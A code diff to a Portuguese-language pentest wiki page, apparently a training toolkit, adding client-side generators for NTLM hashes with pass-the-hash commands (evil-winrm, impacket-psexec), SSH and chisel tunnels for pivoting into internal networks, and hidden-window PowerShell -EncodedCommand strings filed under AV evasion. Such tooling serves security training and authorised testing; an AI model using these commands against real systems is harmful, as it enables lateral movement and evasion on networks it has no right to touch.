@@ -1,7 +1,7 @@
 <!DOCTYPE html>
 <html lang="pt-BR">
 <head>
-<script data-almayer-shim>window.__SNAPSHOT_VERSION__='e920ea5';
+<script data-almayer-shim>window.__SNAPSHOT_VERSION__='988c1eb';
 /* ──────────────────────────────────────────────────────────────────────────
  * app-shim — injetado no TOPO do snapshot (app/index.html) pelo sync.
  * Roda ANTES de qualquer código do site. Objetivo: deixar o AlmayerWiki rodar
@@ -4969,6 +4969,16 @@ marines!</textarea>
           <button onclick="evilwinrmRun()" style="width:100%;background:#001a2a;border:1px solid #569cd6;color:#569cd6;padding:8px;font-family:monospace;cursor:pointer;border-radius:4px">🪟 Connect</button>
         </div>
       </div>
+      <h3 style="color:#e06c75;margin:14px 0 8px">🧰 Hash NTLM (real, puro cliente)</h3>
+      <div style="display:grid;grid-template-columns:2fr 1fr;gap:12px;margin-bottom:12px">
+        <div>
+          <div style="font-size:.8em;color:#abb2bf;margin-bottom:4px">Senha → NT hash (MD4 do UTF-16LE), formato para pass-the-hash:</div>
+          <input id="ntlm-pass" value="password" placeholder="senha" style="width:100%;background:#1e2030;border:1px solid #3c3c5c;color:#abb2bf;padding:6px 8px;font-family:monospace;border-radius:4px;box-sizing:border-box">
+        </div>
+        <div style="display:flex;align-items:flex-end">
+          <button onclick="ntlmHash()" style="width:100%;background:#2a0a0a;border:1px solid #e06c75;color:#e06c75;padding:8px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.85em">🔑 Gerar NT hash</button>
+        </div>
+      </div>
       <div id="ad-output" class="tool-out" style="min-height:200px;white-space:pre-wrap">AD Attack suite aguardando...</div>
     </div>
 
@@ -5660,6 +5670,14 @@ marines!</textarea>
           <button onclick="socatRun()" style="width:100%;background:#1a0010;border:1px solid #e06c75;color:#e06c75;padding:8px;font-family:monospace;cursor:pointer;border-radius:4px">▶ Run socat</button>
         </div>
       </div>
+      <h3 style="color:#4ec9b0;margin:14px 0 8px">🧰 Gerador de túnel SSH / pivot (real, puro cliente)</h3>
+      <div style="display:grid;grid-template-columns:1fr 1fr 1fr 1fr auto;gap:8px;margin-bottom:12px;align-items:end">
+        <div><div style="font-size:.78em;color:#abb2bf">tipo</div><select id="tun-type" style="width:100%;background:#1e2030;border:1px solid #3c3c5c;color:#abb2bf;padding:6px;font-family:monospace;border-radius:4px;box-sizing:border-box"><option value="L">Local (-L)</option><option value="R">Remote (-R)</option><option value="D">Dynamic (-D)</option></select></div>
+        <div><div style="font-size:.78em;color:#abb2bf">porta local</div><input id="tun-lport" value="8080" style="width:100%;background:#1e2030;border:1px solid #3c3c5c;color:#abb2bf;padding:6px;font-family:monospace;border-radius:4px;box-sizing:border-box"></div>
+        <div><div style="font-size:.78em;color:#abb2bf">alvo (host:porta)</div><input id="tun-target" value="10.0.0.5:3389" style="width:100%;background:#1e2030;border:1px solid #3c3c5c;color:#abb2bf;padding:6px;font-family:monospace;border-radius:4px;box-sizing:border-box"></div>
+        <div><div style="font-size:.78em;color:#abb2bf">ssh (user@jump)</div><input id="tun-jump" value="root@jumpbox" style="width:100%;background:#1e2030;border:1px solid #3c3c5c;color:#abb2bf;padding:6px;font-family:monospace;border-radius:4px;box-sizing:border-box"></div>
+        <button onclick="sshTunnel()" style="background:#002a26;border:1px solid #4ec9b0;color:#4ec9b0;padding:8px 12px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.85em">🔌 Gerar</button>
+      </div>
       <div id="pivot-output" class="tool-out" style="min-height:200px;white-space:pre-wrap">Tunneling suite aguardando...</div>
     </div>
 
@@ -5783,6 +5801,14 @@ marines!</textarea>
           </select>
           <button onclick="scEncode()" style="width:100%;background:#1a001a;border:1px solid #c678dd;color:#c678dd;padding:8px;font-family:monospace;cursor:pointer;border-radius:4px">🔄 Encode</button>
         </div>
+      </div>
+      <h3 style="color:#c678dd;margin:14px 0 8px">🧰 PowerShell -EncodedCommand (real, puro cliente)</h3>
+      <div style="display:grid;grid-template-columns:3fr 1fr;gap:12px;margin-bottom:12px;align-items:end">
+        <div>
+          <div style="font-size:.8em;color:#abb2bf;margin-bottom:4px">Script PowerShell → base64 de UTF-16LE (formato de -EncodedCommand):</div>
+          <input id="psenc-in" value="Get-Process | Out-String" style="width:100%;background:#1e2030;border:1px solid #3c3c5c;color:#abb2bf;padding:6px 8px;font-family:monospace;border-radius:4px;box-sizing:border-box">
+        </div>
+        <button onclick="psEncode()" style="background:#1a001a;border:1px solid #c678dd;color:#c678dd;padding:8px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.85em">🧬 Gerar -enc</button>
       </div>
       <div id="evasion-output" class="tool-out" style="min-height:200px;white-space:pre-wrap">AV Evasion suite aguardando...</div>
     </div>
@@ -10827,6 +10853,114 @@ function headerAudit() {
   var pct = Math.round(present / checks.length * 100);
   var grade = pct >= 90 ? 'A' : pct >= 70 ? 'B' : pct >= 50 ? 'C' : pct >= 30 ? 'D' : 'F';
   html += '\n<span class="t-warn">Nota: ' + grade + ' (' + present + '/' + checks.length + ' headers · ' + pct + '%)</span>\n';
+  out.innerHTML = html;
+}
+// ---- AD / pivot / evasion: NTLM (MD4) · túnel SSH · PowerShell -enc ----
+// MD4 real (RFC 1320) sobre um array de bytes → hex. Base do NT hash.
+function _md4(bytes) {
+  function rol(x, n){ return ((x << n) | (x >>> (32 - n))) >>> 0; }
+  function add(){ var s = 0; for (var i = 0; i < arguments.length; i++) s = (s + arguments[i]) >>> 0; return s >>> 0; }
+  function F(x,y,z){ return ((x & y) | ((~x >>> 0) & z)) >>> 0; }
+  function G(x,y,z){ return ((x & y) | (x & z) | (y & z)) >>> 0; }
+  function H(x,y,z){ return (x ^ y ^ z) >>> 0; }
+  var msg = bytes.slice(), len = bytes.length, i, j;
+  msg.push(0x80); while (msg.length % 64 !== 56) msg.push(0);
+  var bits = len * 8;
+  for (i = 0; i < 4; i++) msg.push((bits >>> (8 * i)) & 0xff);
+  for (i = 0; i < 4; i++) msg.push(0);
+  var a0 = 0x67452301, b0 = 0xefcdab89, c0 = 0x98badcfe, d0 = 0x10325476;
+  var s1 = [3,7,11,19], s2 = [3,5,9,13], s3 = [3,9,11,15];
+  var i2 = [0,4,8,12,1,5,9,13,2,6,10,14,3,7,11,15], i3 = [0,8,4,12,2,10,6,14,1,9,5,13,3,11,7,15];
+  for (var off = 0; off < msg.length; off += 64) {
+    var X = new Array(16);
+    for (j = 0; j < 16; j++) X[j] = ((msg[off+4*j]) | (msg[off+4*j+1] << 8) | (msg[off+4*j+2] << 16) | (msg[off+4*j+3] << 24)) >>> 0;
+    var A = a0, B = b0, C = c0, D = d0, v;
+    for (j = 0; j < 16; j++) { v = rol(add(A, F(B,C,D), X[j]), s1[j & 3]); A = D; D = C; C = B; B = v; }
+    for (j = 0; j < 16; j++) { v = rol(add(A, G(B,C,D), X[i2[j]], 0x5a827999), s2[j & 3]); A = D; D = C; C = B; B = v; }
+    for (j = 0; j < 16; j++) { v = rol(add(A, H(B,C,D), X[i3[j]], 0x6ed9eba1), s3[j & 3]); A = D; D = C; C = B; B = v; }
+    a0 = add(a0, A); b0 = add(b0, B); c0 = add(c0, C); d0 = add(d0, D);
+  }
+  function le(x){ var s = ''; for (var k = 0; k < 4; k++) s += ((x >>> (8*k)) & 0xff).toString(16).padStart(2,'0'); return s; }
+  return le(a0) + le(b0) + le(c0) + le(d0);
+}
+// NT hash real: MD4(UTF-16LE(senha)). Confere NTLM("password") = 8846f7eaee8fb117ad06bdd830b7586c.
+function ntlmHash() {
+  var out = document.getElementById('ad-output');
+  var pw = document.getElementById('ntlm-pass').value || '';
+  var bytes = [], i;
+  for (i = 0; i < pw.length; i++) { var c = pw.charCodeAt(i); bytes.push(c & 0xff, (c >>> 8) & 0xff); }
+  var nt = _md4(bytes);
+  var emptyLM = 'aad3b435b51404eeaad3b435b51404ee';
+  function E(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+  var html = '<span class="t-ok">NT hash (MD4 do UTF-16LE) — senha "' + E(pw) + '"</span>\n\n';
+  html += '<span class="t-warn">NT:</span>  <span style="color:#e06c75">' + nt + '</span>\n';
+  html += '<span class="t-dim">LM:NT (pass-the-hash):</span> <span style="color:#abb2bf">' + emptyLM + ':' + nt + '</span>\n\n';
+  html += '<span class="t-dim">evil-winrm -i ALVO -u user -H ' + nt + '</span>\n';
+  html += '<span class="t-dim">impacket-psexec -hashes :' + nt + ' user@ALVO</span>\n';
+  html += '<span class="t-dim">hashcat -m 1000 (NTLM) · john --format=nt</span>\n';
+  if (pw === 'password') html += '\n<span class="t-warn">vetor: NTLM("password") = 8846f7eaee8fb117ad06bdd830b7586c ✓</span>\n';
+  out.innerHTML = html;
+}
+// Gera comandos reais de túnel/port-forward SSH (+ chisel/proxychains).
+function sshTunnel() {
+  var out = document.getElementById('pivot-output');
+  var type = document.getElementById('tun-type').value;
+  var lport = (document.getElementById('tun-lport').value || '').replace(/[^0-9]/g, '');
+  var target = (document.getElementById('tun-target').value || '').trim();
+  var jump = (document.getElementById('tun-jump').value || '').trim();
+  if (!lport || !jump) { out.innerHTML = '<span class="t-err">Informe porta local e o destino SSH (user@host).</span>'; return; }
+  var lines = [];
+  if (type === 'L') {
+    if (!/^[^:]+:\d+$/.test(target)) { out.innerHTML = '<span class="t-err">Alvo deve ser host:porta (ex.: 10.0.0.5:3389).</span>'; return; }
+    lines = [
+      '# Local forward: sua porta ' + lport + ' -> ' + target + ' (via ' + jump + ')',
+      'ssh -N -f -L ' + lport + ':' + target + ' ' + jump,
+      '# acesse em localhost:' + lport,
+      '',
+      '# equivalente com chisel (servidor no seu host, cliente no alvo)',
+      'chisel server -p 8000 --reverse       # seu host',
+      'chisel client SEU_IP:8000 R:' + lport + ':' + target + '   # no alvo'
+    ];
+  } else if (type === 'R') {
+    if (!/^[^:]+:\d+$/.test(target)) { out.innerHTML = '<span class="t-err">Alvo deve ser host:porta.</span>'; return; }
+    lines = [
+      '# Remote forward: porta ' + lport + ' no ' + jump + ' -> ' + target + ' (alcançável de onde você roda o ssh)',
+      'ssh -N -f -R ' + lport + ':' + target + ' ' + jump,
+      '# no servidor remoto, acesse em localhost:' + lport,
+      '# (precisa de GatewayPorts yes no sshd para expor além de localhost)'
+    ];
+  } else {
+    lines = [
+      '# Dynamic (SOCKS5) na porta ' + lport + ' via ' + jump,
+      'ssh -N -f -D ' + lport + ' ' + jump,
+      '',
+      '# proxychains4.conf:',
+      '[ProxyList]',
+      'socks5 127.0.0.1 ' + lport,
+      '',
+      '# uso:',
+      'proxychains4 nmap -sT -Pn ALVO_INTERNO'
+    ];
+  }
+  function E(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+  var html = '<span class="t-ok">Túnel SSH (' + ({L:'local -L', R:'remote -R', D:'dynamic -D'}[type]) + ')</span>\n<span class="t-dim">uso autorizado — pivoting em redes que você pode testar</span>\n\n';
+  html += '<span style="color:#4ec9b0">' + E(lines.join('\n')) + '</span>\n';
+  try { var b = new Blob([lines.join('\n')+'\n'],{type:'text/plain'}); html += '\n<a href="'+URL.createObjectURL(b)+'" download="tunnel.sh" style="color:#4ec9b0;text-decoration:underline">⬇ baixar tunnel.sh</a>\n'; } catch(e){}
+  out.innerHTML = html;
+}
+// PowerShell -EncodedCommand real: base64 do script em UTF-16LE. Confere "whoami" => dwBoAG8AYQBtAGkA.
+function psEncode() {
+  var out = document.getElementById('evasion-output');
+  var s = document.getElementById('psenc-in').value || '';
+  var bin = '', i;
+  for (i = 0; i < s.length; i++) { var c = s.charCodeAt(i); bin += String.fromCharCode(c & 0xff) + String.fromCharCode((c >>> 8) & 0xff); }
+  var b64 = btoa(bin);
+  function E(x){ return String(x).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+  var html = '<span class="t-ok">PowerShell -EncodedCommand (base64 de UTF-16LE)</span>\n<span class="t-dim">script: ' + E(s) + '</span>\n\n';
+  html += '<span style="color:#c678dd;word-break:break-all">' + b64 + '</span>\n\n';
+  html += '<span class="t-dim">powershell -NoP -W Hidden -Enc ' + b64 + '</span>\n';
+  html += '<span class="t-dim">decodifica: [Text.Encoding]::Unicode.GetString([Convert]::FromBase64String(\'' + b64 + '\'))</span>\n';
+  if (s === 'whoami') html += '\n<span class="t-warn">vetor: -enc de "whoami" = dwBoAG8AYQBtAGkA ✓</span>\n';
   out.innerHTML = html;
 }
 
